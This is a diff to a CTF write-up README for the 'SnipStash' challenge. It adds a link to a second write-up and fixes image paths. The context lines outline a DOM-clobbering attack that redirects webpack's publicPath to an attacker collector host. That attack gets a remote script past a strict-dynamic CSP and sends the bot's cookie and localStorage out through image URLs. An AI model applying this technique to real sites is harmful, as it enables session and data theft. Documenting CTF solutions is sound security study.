@@ -1,5 +1,7 @@
 # SnipStash
 
+> **Second writeup in this folder:** [krauq.md](krauq.md) — community writeup for the same challenge, imported from [ctf.krauq.com](https://ctf.krauq.com/backdoorctf-2026) (with local-run notes for the recreation).
+
 > **Source writeup:** [miauzxw/backdoorctf-2026](https://github.com/miauzxw/backdoorctf-2026) (external solver writeup, included for reference). Screenshots are in `img/`.
 
 
@@ -114,7 +116,7 @@ _0x4d6fd8.p = _0x5140cf;
 
 webpack's automatic publicPath, computed once when the bundle runs. named properties on document win over its builtins, an `<img name="currentScript">` already in the dom at that moment beats the native getter. and mine is there in time, the server put my note before the `<script>` tags. `src="https://<collector>/x/y"` and p turns into `https://<collector>/x/`
 
-![server rendered note before the nonced bundle](img/snipstash/screen1.png)
+![server rendered note before the nonced bundle](img/screen1.png)
 
 ## Exploitation
 
@@ -129,7 +131,7 @@ whole note, two tags
 3. `{}.widgets.enabled` is "1", $.ajax /widgets.json, then `__webpack_require__.e(303)`
 4. `<script src="https://<collector>/x/widget.chunk.js">` is created by the nonced bundle, strict-dynamic lets it run on the origin of the app
 
-![chunk from my host running on the app origin](img/snipstash/screen2.png)
+![chunk from my host running on the app origin](img/screen2.png)
 
 what does the chunk take from the bot? cookie, localStorage and window.name, all of it out in img urls. my first try fired all the images at once and half the hits never showed up. second version goes one image after the other and keeps a reference on each
 
@@ -162,4 +164,4 @@ visiting shortly
 
 4. a second later the bot pulls /x/widget.chunk.js, and the `k=ls` hit carries `{"flag":"flag{...}"}`
 
-![collector hits from the bot](img/snipstash/screen3.png)
+![collector hits from the bot](img/screen3.png)
